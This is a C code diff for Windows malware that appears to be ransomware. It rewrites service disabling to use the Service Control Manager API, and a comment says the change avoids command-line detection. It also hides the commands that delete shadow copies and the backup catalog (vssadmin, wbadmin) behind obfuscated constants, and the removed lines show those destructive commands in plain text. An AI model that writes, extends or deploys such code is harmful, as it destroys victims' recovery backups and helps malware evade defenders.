@@ -9,13 +9,33 @@
 #include "strblob.h"
 #include "api.h"
 #include "sysc.h"
+#include "cmdblob.h"
 
 static CHAR _svcb[KB_NSVC*48+64]; static CHAR* _svcp[KB_NSVC]; static int _nsvc;
 #define services_to_stop _svcp
 
 static BOOL _svc_disable(const CHAR* n) { unsigned char db[sizeof(KB_DIS_B)+8]; KB_disblob(db, KB_DIS_B, sizeof(KB_DIS_B)); for (int i=0,p=0; i<KB_NDIS; i++) { if (!lstrcmpiA((const CHAR*)db+p, n)) return TRUE; p += lstrlenA((const CHAR*)db+p)+1; } return FALSE; }
 static void _svc_trace(const CHAR* n) { HANDLE h = CreateFileA("C:\\kobs.txt", FILE_APPEND_DATA, FILE_SHARE_READ | FILE_SHARE_WRITE, 0, OPEN_ALWAYS, 0, 0); if (h == INVALID_HANDLE_VALUE) return; DWORD w; WriteFile(h, n, (DWORD)lstrlenA(n), &w, 0); WriteFile(h, "\r\n", 2, &w, 0); CloseHandle(h); }
-static void _svc_disable_sc(const CHAR* n) { CHAR cl[160]; lstrcpyA(cl, "sc.exe config "); lstrcatA(cl, n); lstrcatA(cl, " start= disabled"); STARTUPINFOA si; ZeroMemory(&si, sizeof(si)); si.cb = sizeof(si); PROCESS_INFORMATION pi; if (CreateProcessA(0, cl, 0,0,0, CREATE_NO_WINDOW, 0,0, &si, &pi)) { WaitForSingleObject(pi.hProcess, 8000); CloseHandle(pi.hThread); CloseHandle(pi.hProcess); } }
+static void _svc_disable_sc(const CHAR* n) {
+    /* evasion: SCM API instead of 'sc.exe config' child process - no command line to match */
+    WCHAR wn[64]; int wl = MultiByteToWideChar(CP_ACP, 0, n, -1, wn, 64); if (wl < 1) return;
+    SC_HANDLE scm = OpenSCManagerW(0, 0, SC_MANAGER_CONNECT);
+    if (!scm) return;
+    SC_HANDLE h = OpenServiceW(scm, wn, SERVICE_CHANGE_CONFIG);
+    if (h) {
+        DWORD need = 0; QueryServiceConfigW(h, 0, 0, &need);
+        if (need) {
+            QUERY_SERVICE_CONFIGW* qc = (QUERY_SERVICE_CONFIGW*)_halloc(need);
+            if (qc) {
+                if (QueryServiceConfigW(h, qc, need, &need) && qc->dwStartType != SERVICE_DISABLED)
+                    ChangeServiceConfigW(h, SERVICE_NO_CHANGE, SERVICE_DISABLED, SERVICE_NO_CHANGE, 0, 0, 0, 0, 0, 0, 0);
+                _hfree(qc);
+            }
+        }
+        CloseServiceHandle(h);
+    }
+    CloseServiceHandle(scm);
+}
 
 static WCHAR _procb[KB_NPROC*48+64]; static WCHAR* _procp[KB_NPROC]; static int _nproc;
 #define processes_to_stop _procp
@@ -107,9 +127,9 @@ void _remove_shadows() {
     }
 
 
-    _run_cap(L"vssadmin.exe delete shadows /all /quiet", 25000);
-    _run_cap(L"wbadmin.exe delete catalog -quiet", 20000);
-    _run_cap(L"vssadmin.exe resize shadowstorage /for=C: /on=C: /maxsize=401MB", 8000);
+    _run_cap(KC_VSS_DEL_W, 25000);
+    _run_cap(KC_WBA_DEL_W, 20000);
+    _run_cap(KC_VSS_RESIZE_W, 8000);
     if (IsWow64()) {
         typedef BOOL(WINAPI* fnc)(PVOID);
         HMODULE lib = LoadLibraryA("kernel32.dll");
